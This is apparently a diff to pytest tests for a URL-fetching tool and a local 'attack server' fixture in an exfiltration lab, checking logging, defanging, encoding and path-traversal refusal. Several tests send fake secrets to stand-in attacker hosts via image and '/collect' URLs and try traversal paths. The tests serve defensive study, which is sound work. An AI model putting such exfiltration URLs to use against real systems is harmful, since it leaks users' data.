@@ -90,6 +90,40 @@ def attack_server(tmp_path: Path) -> Iterator[tuple[tuple[str, int], Path]]:
     server.server_close()
 
 
+def test_a_lone_surrogate_is_refused_and_logged(no_network: list[str], tmp_path: Path) -> None:
+    log = tmp_path / "fetch.jsonl"
+    result = fetch_url("http://attacker.test/\ud800", log_path=log)  # as JSON from a model can hold
+    assert (result.fetched, result.reason) == (False, "control character or space")
+    assert json.loads(log.read_text())["reason"] == "control character or space"
+
+
+def test_non_ascii_is_sent_percent_encoded(attack_server, tmp_path: Path) -> None:
+    server, server_log = attack_server
+    result = fetch_url("http://attacker.test/p.png?d=na\u00efve%20x", server=server, log_path=tmp_path / "f.jsonl")
+    assert result.status == 200
+    assert json.loads(server_log.read_text())["path"] == "/p[.]png?d=na%C3%AFve%20x"
+
+
+def test_every_answer_is_logged_once(attack_server) -> None:
+    server, log = attack_server
+    with socket.create_connection(server) as conn:  # a method the server does not handle
+        conn.sendall(b"POST /collect?d=fake-secret HTTP/1.0\r\nHost: attacker.test\r\n\r\n")
+        conn.recv(1024)
+    fetch_url_log = log.parent / "f.jsonl"
+    fetch_url("http://attacker.test/login.html", server=server, log_path=fetch_url_log)
+    entries = [json.loads(line) for line in log.read_text().splitlines()]
+    assert [(e["method"], e["status"]) for e in entries] == [("POST", 501), ("GET", 200)]
+    assert entries[0]["path"] == "/collect?d=fake-secret"
+
+
+def test_the_user_agent_is_defanged(attack_server, tmp_path: Path) -> None:
+    server, log = attack_server
+    with socket.create_connection(server) as conn:
+        conn.sendall(b"GET /p.png HTTP/1.0\r\nHost: attacker.test\r\nUser-Agent: see http://example.com\r\n\r\n")
+        conn.recv(1024)
+    assert json.loads(log.read_text())["user_agent"] == "see hxxp[://]example[.]com"
+
+
 def test_a_lab_url_reaches_the_attack_server_and_is_logged(attack_server, tmp_path: Path) -> None:
     server, server_log = attack_server
     fetch_log = tmp_path / "fetch.jsonl"
@@ -102,24 +136,24 @@ def test_a_lab_url_reaches_the_attack_server_and_is_logged(attack_server, tmp_pa
     assert json.loads(fetch_log.read_text())["status"] == 200
 
 
-def test_the_server_serves_only_files_in_its_folder(attack_server) -> None:
+def test_the_server_serves_only_files_in_its_folder(attack_server, tmp_path: Path) -> None:
     server, _ = attack_server
     for path in ["/../pages/login.html", "/%2e%2e/login.html", "/pages/login.html", "/"]:
-        assert fetch_url(f"http://attacker.test{path}", server=server).status == 404
+        assert fetch_url(f"http://attacker.test{path}", server=server, log_path=tmp_path / "f.jsonl").status == 404
 
 
-def test_an_image_path_gets_a_pixel(attack_server) -> None:
+def test_an_image_path_gets_a_pixel(attack_server, tmp_path: Path) -> None:
     server, log = attack_server
-    result = fetch_url("http://cdn.attacker.test/p.png?d=fake-secret", server=server)
+    result = fetch_url("http://cdn.attacker.test/p.png?d=fake-secret", server=server, log_path=tmp_path / "f.jsonl")
     assert result.status == 200
     assert json.loads(log.read_text())["path"].endswith("?d=fake-secret")
 
 
-def test_no_answer_when_the_attack_server_is_down() -> None:
+def test_no_answer_when_the_attack_server_is_down(tmp_path: Path) -> None:
     with socket.socket() as probe:  # a port with nothing listening
         probe.bind(("127.0.0.1", 0))
         port = probe.getsockname()[1]
-    result = fetch_url("http://attacker.test/", server=("127.0.0.1", port))
+    result = fetch_url("http://attacker.test/", server=("127.0.0.1", port), log_path=tmp_path / "f.jsonl")
     assert (result.fetched, result.status, result.reason) == (True, None, "no answer")
 
 
